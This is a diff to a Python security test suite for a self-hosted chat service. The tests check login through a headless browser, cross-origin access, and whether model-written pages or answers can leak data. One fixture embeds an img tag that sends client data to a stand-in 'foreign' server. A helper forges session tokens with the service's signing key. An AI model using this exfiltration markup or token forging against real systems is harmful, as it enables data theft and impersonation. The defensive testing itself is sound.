@@ -317,7 +317,7 @@ class Browser:
                                   pass_fds=(there[0], back[1]), stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
         os.close(there[0])
         os.close(back[1])
-        self.to, self.at, self.n, self.rest = there[1], back[0], 0, b""
+        self.to, self.at, self.n, self.rest, self.who = there[1], back[0], 0, b"", ""
 
     def call(self, method, at=None, **params):
         self.n += 1
@@ -333,15 +333,34 @@ class Browser:
             if v.get("id") == self.n:
                 return v.get("result") or {}
 
-    def page(self, url, token, words):
-        """Текст страницы, как его видит вошедший человек: ждёт на ней слов words, а потом ещё пять
-        секунд — столько, чтобы картинки и скрипты успели уйти куда хотели."""
+    def page(self, url, words, who="", types=""):
+        """Текст страницы, как его видит человек who (или не вошедший): ждёт на ней слов words, а
+        потом ещё пять секунд — столько, чтобы картинки и скрипты успели уйти куда хотели. Входит
+        человек сам, почтой и паролем на странице входа: с 0.14.2 вход браузера — в cookie,
+        которых скрипту страницы не видно. types — вопрос, который он на ней напишет."""
         tab = self.call("Target.createTarget", url="about:blank")["targetId"]
         at = self.call("Target.attachToTarget", targetId=tab, flatten=True)["sessionId"]
+        run = lambda js: (self.call("Runtime.evaluate", at, expression=js).get("result") or {}).get("value")
+        text = lambda: run("document.body ? document.body.innerText : ''") or ""
         self.call("Page.enable", at)
-        self.call("Page.addScriptToEvaluateOnNewDocument", at, source="try { localStorage.setItem('token', %s) } catch (e) {}" % json.dumps(token) if token else "")
+        if who and self.who != who:
+            self.call("Page.navigate", at, url=CHAT + "/auth")
+            waits(lambda: run("!!document.getElementById('password')"), 60)
+            for field, value in (("email", email(who)), ("password", "Check-%s-1" % who)):
+                run("document.getElementById(%s).focus()" % json.dumps(field))
+                self.call("Input.insertText", at, text=value)
+            run("document.querySelector('form button[type=submit]').click()")
+            if waits(lambda: run("location.pathname") != "/auth", 60) is None:
+                sys.exit("FAILED: %s does not get in on the sign-in page: %s" % (who, text()))
+            self.who = who
         self.call("Page.navigate", at, url=url)
-        text = lambda: (self.call("Runtime.evaluate", at, expression="document.body ? document.body.innerText : ''").get("result") or {}).get("value") or ""
+        if types:
+            waits(lambda: run("!!document.querySelector('#chat-input[contenteditable=true], #chat-input [contenteditable=true], textarea#chat-input')"), 60)
+            time.sleep(2)
+            run("(document.querySelector('#chat-input [contenteditable=true]') || document.getElementById('chat-input')).focus()")
+            self.call("Input.insertText", at, text=types)
+            for kind in ("keyDown", "keyUp"):
+                self.call("Input.dispatchKeyEvent", at, type=kind, key="Enter", code="Enter", windowsVirtualKeyCode=13, **({"text": "\r"} if kind == "keyDown" else {}))
         waits(lambda: words in text(), 60)
         time.sleep(5)
         out = text()
@@ -380,14 +399,23 @@ def signin(email, password):
     return v["token"] if code == 200 else ""
 
 
+def number(email):
+    """Номер человека в чате."""
+    db = sqlite3.connect("file:%s/chat/webui.db?mode=ro" % VAR, uri=True)
+    who = db.execute("SELECT id FROM user WHERE email = ?", (email,)).fetchone()[0]
+    db.close()
+    return who
+
+
 def session(email):
-    """Вход человека, как его выдаёт чат: перезапуск чата он переживает, пароль для него не нужен."""
+    """Вход человека без его пароля, каким чат сам делает поручённое ему (вид automation): перезапуск
+    чата он переживает, а строки в базе чата, как вход со страницы, не требует."""
     db = sqlite3.connect("file:%s/chat/webui.db?mode=ro" % VAR, uri=True)
     who, stamp = db.execute("SELECT u.id, a.session_stamp FROM user u JOIN auth a ON a.id = u.id WHERE u.email = ?", (email,)).fetchone()
     db.close()
     b64 = lambda v: base64.urlsafe_b64encode(v).rstrip(b"=")
     now = int(time.time())
-    body = b64(b'{"alg":"HS256","typ":"JWT"}') + b"." + b64(json.dumps({"id": who, "typ": "session", "session_stamp": stamp, "iat": now, "exp": now + 7200, "jti": str(uuid.uuid4())}).encode())
+    body = b64(b'{"alg":"HS256","typ":"JWT"}') + b"." + b64(json.dumps({"id": who, "typ": "automation", "session_stamp": stamp, "iat": now, "exp": now + 7200, "jti": str(uuid.uuid4())}).encode())
     return (body + b"." + b64(hmac.new(read(ETC + "/chat/session.key").strip().encode(), body, hashlib.sha256).digest())).decode()
 
 
@@ -399,7 +427,7 @@ class Talk:
     """Разговор, как его ведёт страница чата: вопрос, «Попробовать снова», правка вопроса, «стоп»."""
 
     def __init__(self, who, model="office-agent"):
-        self.token, self.model, self.chat, self.last = session(email(who)), model, None, None
+        self.who, self.token, self.model, self.chat, self.last = who, session(email(who)), model, None, None
 
     def send(self, text, parent="last", question=None, wait=90):
         parent = self.last if parent == "last" else parent
@@ -674,7 +702,7 @@ check(abs(float(price()) - start * 1.21) < 0.02, "the next question does")
 check([a.get("cause") for a in acts(t.chat) if a["outcome"] == "refused"] == ["asked-again"] * 2, "the receipts name the cause", acts(t.chat))
 # Разговором поделились, с правом отвечать: кнопка под чужим ответом есть и у коллеги (P-1177).
 once, k = price(), Talk("kim")
-grant = {"share_mode": "continue", "access_grants": [{"principal_type": "user", "permission": "read", "principal_id": fetch(CHAT + "/api/v1/auths/", k.token)[1]["id"]}]}
+grant = {"share_mode": "continue", "access_grants": [{"principal_type": "user", "permission": "read", "principal_id": number(email(k.who))}]}
 shared = [fetch(CHAT + "/api/v1/chats/%s/share" % t.chat, t.token, {"share_mode": "continue"}, "POST")[0], fetch(CHAT + "/api/v1/chats/shared/%s/access/update" % t.chat, t.token, grant, "POST")[0]]
 k.chat, k.before, k.question = t.chat, t.before, t.question
 r = k.again("[ten] И ещё на 10 %")
@@ -768,16 +796,37 @@ if Browser.PROGRAM is None:
     print("skip the chat's page: no Chrome on this machine", flush=True)
 else:
     chrome, extra = Browser(), ETC + "/chat/extra.env"
-    check("Войти" in (text := chrome.page(CHAT + "/auth", "", "Войти")) or "Sign in" in text, "the sign-in page of the chat opens in Chrome", text)
+    check("Войти" in (text := chrome.page(CHAT + "/auth", "Войти")) or "Sign in" in text, "the sign-in page of the chat opens in Chrome", text)
     t = Talk("ivanov", model="office-model")
     r = t.send("[leak] Что в заказе 4?")
     check("Это всё." in r["text"], "a model answers with a picture of a foreign server and with a script", r)
-    text = chrome.page(CHAT + "/c/" + t.chat, t.token, "Это всё.")
+    text = chrome.page(CHAT + "/c/" + t.chat, "Это всё.", t.who)
     check("Вот заказ номер четыре." in text and "Это всё." in text and LEAKED == [], "the page shows the answer, and the foreign server is asked for nothing", [text, LEAKED])
+    text = chrome.page(CHAT + "/", "Просто ответ", t.who, "Привет")
+    check("Привет" in text and "Просто ответ" in text, "a question typed on the page gets its answer there", text)
+    # Страница другой службы на этой же машине — другой адрес: чат не даёт ей прочесть, что
+    # ответил вошедшему, и не открывает соединения, по которому идут ответы (P-1197).
+    def reads(origin):
+        seen = urllib.request.Request(CHAT + "/api/v1/chats/", headers={"Origin": origin, "Cookie": "token=" + t.token})
+        with urllib.request.build_opener(urllib.request.ProxyHandler({}), urllib.request.HTTPSHandler(context=TLS)).open(seen, timeout=60) as r:
+            return r.status, r.headers["Access-Control-Allow-Origin"], fetch(CHAT + "/ws/socket.io/?EIO=4&transport=polling", headers={"Origin": origin})[0]
+
+    got = [reads(o) for o in (CHAT, CHAT.replace("8447", "8096"), "https://chat.elsewhere.example:8447")]
+    check(got == [(200, CHAT, 200), (200, None, 400), (200, None, 400)], "the chat lets its own page read it, and not a page of another service of this machine", got)
+    kept = {"title": "Заказ 4", "operations": [{"op": "put", "path": "index.html", "content": "<p>Отчёт</p><img src='http://127.0.0.1:%d/saved?d=client-4'>" % FOREIGN}]}
+    code, v = fetch(CHAT + "/api/v1/artifacts/create", t.token, kept)
+    check(code == 403 and not fetch(CHAT + "/api/config", t.token)[1]["features"]["tether"], "a page that a model wrote is not kept in the chat, and nobody adds a model of their own through Tether", v)
     own = read(extra)
+    write(extra, own + "ENABLE_ARTIFACTS=True\n")
+    must("systemctl", "restart", "eschat")
+    check(waits(lambda: fetch(CHAT + "/health")[0] == 200, 120) is not None, "the chat with such pages on")
+    v = fetch(CHAT + "/api/v1/artifacts/create", t.token, kept)[1]
+    chrome.page(CHAT + "/artifacts/%s" % v.get("id"), kept["title"], t.who)
+    check(set(LEAKED) == {"/saved?d=client-4"}, "there a picture of such a page gets to the foreign server past the chat's policy: this is why they are off", [LEAKED, v])
+    LEAKED.clear()
     write(extra, own + "CONTENT_SECURITY_POLICY=\n")
     must("systemctl", "restart", "eschat")
-    check(waits(lambda: fetch(CHAT + "/health")[0] == 200, 120) is not None and "Это всё." in chrome.page(CHAT + "/c/" + t.chat, t.token, "Это всё.") and
+    check(waits(lambda: fetch(CHAT + "/health")[0] == 200, 120) is not None and "Это всё." in chrome.page(CHAT + "/c/" + t.chat, "Это всё.", t.who) and
           {p.split("?")[0] for p in LEAKED} == {"/picture", "/script"}, "without the policy both get there: this check would see a leak", LEAKED)
     write(extra, own)
     must("systemctl", "restart", "eschat")
@@ -802,14 +851,12 @@ provider = company.start(idp)
 
 
 def comes(who, way="oidc", steps=None):
-    token, how = company.browse(CHAT, way, who, idp + "/browser.crt", steps)
+    token, how = company.browse(CHAT, way, who, idp + "/browser.crt", steps, ENDS)
     return (fetch(CHAT + "/api/v1/auths/", token)[1] if token else {}), token, how
 
 
-def left(token):
-    """Часов до конца входа."""
-    body = token.split(".")[1]
-    return (json.loads(base64.urlsafe_b64decode(body + "=" * (-len(body) % 4)))["exp"] - time.time()) / 3600
+ENDS = {}  # вход в браузере -> когда он кончится
+left = lambda token: (ENDS[token] - time.time()) / 3600
 
 
 # Пока люди заводят записи сами, почту каждый называет сам, и чужую тоже (P-1183): одну
@@ -821,7 +868,7 @@ check(code == 0 and [v.get("role") for v in new.values()] == ["pending"] * 2 and
       signin(email("akhmetov"), "Check-akhmetov-1") != "", "people register themselves; one of them is approved", [out, new])
 users = lambda: {u["email"]: u["id"] for u in fetch(CHAT + "/api/v1/users/all", admin)[1]["users"]}
 ids_of = {e: i for e, i in users().items() if e != email("visitor")}
-old = signin(email("petrova"), "Check-petrova-1")
+old = company.enter(CHAT, email("petrova"), "Check-petrova-1", idp + "/browser.crt", ENDS)
 check(left(old) > 600 and fetch(CHAT + "/api/v1/auths/", old)[0] == 200, "a sign-in by password lasts four weeks")
 secret = ["--sso-client-id", "chat", "--sso-secret", idp + "/client.secret"]
 code, out = sh(dist + "/install-chat.sh", "--no-signup", "--sso", "oidc", "--sso-url", "https://localhost:9447", *secret)
